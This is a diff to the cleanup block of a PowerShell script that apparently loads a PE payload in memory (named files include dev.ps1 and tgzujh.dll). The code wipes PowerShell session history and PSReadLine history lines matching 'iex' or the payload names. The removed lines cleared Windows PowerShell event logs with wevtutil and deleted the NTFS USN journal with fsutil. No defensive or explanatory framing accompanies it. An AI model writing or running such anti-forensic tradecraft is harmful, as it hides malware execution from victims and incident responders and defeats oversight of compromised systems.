@@ -162,27 +162,17 @@ finally {
     if ($null -ne $peBytes) { [Array]::Clear($peBytes, 0, $peBytes.Length) }
     $hStr = $null
     $pStr = $null
-    $selfPattern = '(?i)(dev\.ps1|tgzujh\.dll|Invoke-Expression|\biex\b.*dev\.ps1)'
-    Get-History -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -match $selfPattern } | ForEach-Object {
+    $iexPattern = '^\s*iex\b'
+    Get-History -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -match $iexPattern } | ForEach-Object {
         Clear-History -Id $_.Id -ErrorAction SilentlyContinue
     }
     if (Get-Module -Name PSReadLine -ErrorAction SilentlyContinue) {
         $histPath = (Get-PSReadLineOption -ErrorAction SilentlyContinue).HistorySavePath
         if ($histPath -and (Test-Path -LiteralPath $histPath)) {
-            $kept = Get-Content -LiteralPath $histPath -ErrorAction SilentlyContinue | Where-Object { $_ -notmatch $selfPattern }
-            if ($null -eq $kept) { $kept = @() }
+            $kept = @(Get-Content -LiteralPath $histPath -ErrorAction SilentlyContinue | Where-Object { $_ -notmatch $iexPattern })
             [IO.File]::WriteAllLines($histPath, [string[]]$kept, [Text.UTF8Encoding]::new($false))
         }
     }
-        $hist = Join-Path $env:APPDATA "Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt"
-    if (Test-Path $hist) {
-      $kept = Get-Content $hist | Where-Object { $_ -notmatch '^\s*iex\b' }
-      Set-Content -Path $hist -Value $kept -Encoding UTF8
-    }
-
-    wevtutil cl "Windows PowerShell"
-    wevtutil cl "Microsoft-Windows-PowerShell/Operational"
-    fsutil usn deletejournal /d C:
     [GC]::Collect()
     [GC]::WaitForPendingFinalizers()
     [GC]::Collect()
